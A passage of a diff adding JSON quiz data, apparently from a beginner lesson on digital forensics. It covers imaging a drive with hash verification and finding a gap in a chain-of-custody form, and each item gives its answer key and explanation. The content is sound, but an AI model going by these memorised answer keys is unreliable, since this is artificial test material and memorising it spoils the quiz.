+                {
+                  "id": "b",
+                  "text": "Move the files to a USB stick"
+                },
+                {
+                  "id": "c",
+                  "text": "Open the files on the PC"
+                },
+                {
+                  "id": "d",
+                  "text": "Work on an exact copy"
+                }
+              ],
+              "answer": "d",
+              "why": "They make an exact copy of the drive and leave the original alone. A hash, a kind of fingerprint, proves that both are the same."
+            }
+          ]
+        },
+        {
+          "id": "form",
+          "name": "Chain of custody form",
+          "table": {
+            "columns": [
+              "Date and time",
+              "Given by",
+              "Taken by",
+              "Reason"
+            ],
+            "rows": [
+              [
+                "Mon 2:10 pm",
+                "R. Diaz",
+                "S. Okafor",
+                "Bring to the security office"
+              ],
+              [
+                "Mon 2:25 pm",
+                "S. Okafor",
+                "Evidence safe",
+                "Locked away"
+              ],
+              [
+                "Wed 9:00 am",
+                "T. Reyes",
+                "Lab",
+                "Make a copy"
+              ]
+            ]
+          },
+          "fields": [
+            {
+              "id": "f7",
+              "label": "What's wrong with this form?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "It doesn't show who took the drive out of the safe"
+                },
+                {
+                  "id": "b",
+                  "text": "It has too many columns"
+                },
+                {
+                  "id": "c",
+                  "text": "The lab isn't allowed to have it"
+                },
+                {
+                  "id": "d",
+                  "text": "The times are too exact"
+                }
+              ],
+              "answer": "a",
+              "why": "The safe has it on Monday, but on Wednesday T. Reyes hands it over. Nothing shows when T. Reyes got it."
+            },
+            {
+              "id": "f8",
+              "label": "Why does that matter?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Someone could have changed the evidence, so it may not count"
+                },
+                {
+                  "id": "b",
+                  "text": "The drive will run slower"
+                },
+                {
+                  "id": "c",
+                  "text": "The form must be typed"
+                },
+                {
+                  "id": "d",
+                  "text": "The warranty ends"
+                }
+              ],
+              "answer": "a",
+              "why": "The form has to show who had the evidence at every moment."
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
